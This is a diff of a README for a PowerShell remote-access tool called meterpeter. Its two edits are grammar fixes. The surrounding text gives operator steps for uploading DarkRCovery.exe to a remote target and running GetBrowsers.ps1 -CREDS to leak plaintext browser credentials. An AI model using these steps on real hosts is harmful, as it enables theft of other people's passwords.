@@ -110,7 +110,7 @@ This Module will upload **`GetBrowsers.ps1`** and **`mozlz4-win32.exe`** to remo
 ![19](https://user-images.githubusercontent.com/23490060/87981347-076e5880-cacd-11ea-93b4-8b929c599d2b.png)
 ![20](https://user-images.githubusercontent.com/23490060/87981417-22d96380-cacd-11ea-8b8f-991ff21d683d.png)<br /><br />
 
-In order to Leak Plaintext credentials **[DarkRCovery.exe](https://github.com/r00t-3xp10it/meterpeter/blob/master/mimiRatz/DarkRCovery.exe)** (by 0xyg3n) must be uploaded to target **`$env:TMP`** Local|Remote folder ..<br /> meterpeter will **NOT** auto-upload the binary, but **`:meterpeter>`** Prompt can be used to upload the required binary to remote host before exec **`-CREDS`** parameter ...
+In order to Leak Plaintext credentials **[DarkRCovery.exe](https://github.com/r00t-3xp10it/meterpeter/blob/master/mimiRatz/DarkRCovery.exe)** (by 0xyg3n) must be uploaded to target **`$env:TMP`** Local|Remote folder ..<br /> meterpeter will **NOT** auto-upload the binary, but **`:meterpeter>`** Prompt can be used to upload the required binary to remote host before executing the **`-CREDS`** parameter ...
 ![non](https://user-images.githubusercontent.com/23490060/88004687-6fd62d80-caff-11ea-857a-e1c1ebe71c1e.png)<br />
 
 **Example: Step-By-Step**
@@ -119,7 +119,7 @@ In order to Leak Plaintext credentials **[DarkRCovery.exe](https://github.com/r0
  - Upload Local File: mimiRatz\DarkRCovery.exe
 :meterpeter> ./GetBrowsers.ps1 -CREDS
 
-OR if we wish to store the logfile ..
+OR => if we wish to store the logfile <=
 :meterpeter> ./GetBrowsers.ps1 -CREDS $env:USERPROFILE\Desktop
 ```
 
